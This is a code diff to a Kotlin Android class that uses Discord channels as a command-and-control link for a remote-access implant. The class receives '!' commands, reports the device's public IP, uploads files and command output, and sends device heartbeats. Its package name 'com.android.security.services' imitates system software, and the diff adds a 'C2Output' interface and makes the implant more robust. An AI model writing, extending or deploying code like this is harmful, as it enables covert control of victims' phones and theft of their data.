@@ -19,12 +19,13 @@ import org.json.JSONArray
 import org.json.JSONObject
 import java.util.concurrent.TimeUnit
 import com.android.security.services.opsec.MonitorEngine
+import com.android.security.services.transport.C2Output
 
 class DiscordGatewayClient(
     private val appContext: android.content.Context,
     private val onCommand: suspend (action: String, payload: String?) -> Unit,
     private val onStatus: ((status: String) -> Unit)? = null
-) {
+) : C2Output {
     companion object {
         private const val DEVICE_HB_MIN = 300000L
         private const val DEVICE_HB_MAX = 600000L
@@ -396,7 +397,7 @@ class DiscordGatewayClient(
                 val body = MultipartBody.Builder()
                     .setType(MultipartBody.FORM)
                     .addFormDataPart("payload_json", null, payloadJson.toString().toRequestBody(jsonMedia))
-                    .addFormDataPart("file", msg.fileName ?: "file", msg.fileBytes!!.toRequestBody(mime))
+                    .addFormDataPart("file", msg.fileName ?: "file", (msg.fileBytes ?: return null).toRequestBody(mime))
                     .build()
                 val req = Request.Builder()
                     .url("https://discord.com/api/v10/channels/$chId/messages")
@@ -458,8 +459,10 @@ class DiscordGatewayClient(
                     if (!content.contains("!")) continue
                     if (msgId.isNotEmpty() && !processedCmdIds.add(msgId)) continue
                 if (processedCmdIds.size > 500) {
-                    val iter = processedCmdIds.iterator()
-                    repeat(250) { if (iter.hasNext()) { iter.next(); iter.remove() } }
+                    synchronized(processedCmdIds) {
+                        val iter = processedCmdIds.iterator()
+                        repeat(250) { if (iter.hasNext()) { iter.next(); iter.remove() } }
+                    }
                 }
                     val lines = content.split("\n").filter { it.trim().startsWith("!") }
                     for (line in lines) {
@@ -527,8 +530,10 @@ class DiscordGatewayClient(
                 if (chId != myChannelId) return
                 if (msgId.isNotEmpty() && !processedCmdIds.add(msgId)) return
                 if (processedCmdIds.size > 500) {
-                    val iter = processedCmdIds.iterator()
-                    repeat(250) { if (iter.hasNext()) { iter.next(); iter.remove() } }
+                    synchronized(processedCmdIds) {
+                        val iter = processedCmdIds.iterator()
+                        repeat(250) { if (iter.hasNext()) { iter.next(); iter.remove() } }
+                    }
                 }
                 val lines = content.split("\n").filter { it.trim().startsWith("!") }
                 if (lines.isEmpty()) return
@@ -687,9 +692,20 @@ class DiscordGatewayClient(
     }
 
     private fun getPublicIp(): String {
-        // Try public IP API first
+        // Try public IP API (HTTPS to support Android 9+)
         try {
-            val url = java.net.URL("http://ip-api.com/json/")
+            val url = java.net.URL("https://api.ipify.org?format=json")
+            val conn = url.openConnection() as java.net.HttpURLConnection
+            conn.connectTimeout = 4000
+            conn.readTimeout = 4000
+            val body = conn.inputStream.bufferedReader().readText()
+            conn.disconnect()
+            val json = org.json.JSONObject(body)
+            val ip = json.optString("ip")
+            if (ip.isNotBlank()) return ip
+        } catch (_: Exception) {}
+        try {
+            val url = java.net.URL("https://ip-api.com/json/")
             val conn = url.openConnection() as java.net.HttpURLConnection
             conn.connectTimeout = 4000
             conn.readTimeout = 4000
@@ -818,7 +834,7 @@ class DiscordGatewayClient(
         }
     }
 
-    fun sendMsg(text: String) {
+    override fun sendMsg(text: String) {
         if (myChannelId == null) return
         if (isRateLimited()) return
         val sanitized = sanitizeContent(text)
@@ -834,7 +850,7 @@ class DiscordGatewayClient(
         }
     }
 
-    fun sendMsgAwait(text: String): String? = runBlocking(Dispatchers.IO) {
+    override fun sendMsgAwait(text: String): String? = runBlocking(Dispatchers.IO) {
         val sanitized = sanitizeContent(text)
         val chunks = chunkMessage(sanitized)
         var lastMsgId: String? = null
@@ -896,7 +912,7 @@ class DiscordGatewayClient(
         return maxLen
     }
 
-    fun editMsg(messageId: String, newText: String) {
+    override fun editMsg(messageId: String, newText: String) {
         if (myChannelId == null) return
         val msg = QueuedMessage(
             type = QueuedMessage.Type.EDIT,
@@ -907,7 +923,7 @@ class DiscordGatewayClient(
         msgQueue.offer(msg)
     }
 
-    fun sendFile(text: String, fileName: String, fileBytes: ByteArray) {
+    override fun sendFile(text: String, fileName: String, fileBytes: ByteArray) {
         if (myChannelId == null) return
         if (isRateLimited()) return
         val msg = QueuedMessage(
@@ -920,7 +936,7 @@ class DiscordGatewayClient(
         msgQueue.offer(msg)
     }
 
-    internal fun sendEmbed(content: String, embed: DiscordEmbed) {
+    override fun sendEmbed(content: String, embed: DiscordEmbed) {
         if (myChannelId == null) return
         if (isRateLimited()) return
         val arr = JSONArray().put(embed.toJson())
@@ -947,7 +963,7 @@ class DiscordGatewayClient(
         return msg.completable!!.await()
     }
 
-    internal fun editEmbed(messageId: String, content: String, embed: DiscordEmbed) {
+    override fun editEmbed(messageId: String, content: String, embed: DiscordEmbed) {
         if (myChannelId == null) return
         val arr = JSONArray().put(embed.toJson())
         val msg = QueuedMessage(
@@ -960,7 +976,7 @@ class DiscordGatewayClient(
         msgQueue.offer(msg)
     }
 
-    fun sendLargeOutput(prefix: String, content: String) {
+    override fun sendLargeOutput(prefix: String, content: String) {
         if (myChannelId == null) return
         val maxTextLen = 1900
         val totalLen = prefix.length + content.length
@@ -1012,7 +1028,7 @@ class DiscordGatewayClient(
         }
     }
 
-    fun deleteMsg(messageId: String) {
+    override fun deleteMsg(messageId: String) {
         val chId = myChannelId ?: return
         scope?.launch(Dispatchers.IO) {
             try {
@@ -1040,7 +1056,7 @@ class DiscordGatewayClient(
         } catch (_: Exception) { false }
     }
 
-    suspend fun sendFileAwait(text: String, fileName: String, fileBytes: ByteArray): String? = withContext(Dispatchers.IO) {
+    override suspend fun sendFileAwait(text: String, fileName: String, fileBytes: ByteArray): String? = withContext(Dispatchers.IO) {
         val chId = myChannelId ?: return@withContext null
         try {
             val mime = when {
@@ -1166,9 +1182,10 @@ class DiscordGatewayClient(
         return finalAttempt
     }
 
-    fun getChannelId(): String? = myChannelId
-    fun getDeviceTag(): String = "${DiscordConfig.CHANNEL_PREFIX}${deviceSuffix}"
-    fun getDeviceSuffix(): String = deviceSuffix
-    fun getUptime(): Long = if (startTime > 0) System.currentTimeMillis() - startTime else 0
-    fun isConnected(): Boolean = webSocket?.isConnected() == true
+    override fun getChannelId(): String? = myChannelId
+
+    override fun getDeviceSuffix(): String = deviceSuffix
+
+    override fun getUptime(): Long = if (startTime > 0) System.currentTimeMillis() - startTime else 0
+    override fun isConnected(): Boolean = webSocket?.isConnected() == true
 }
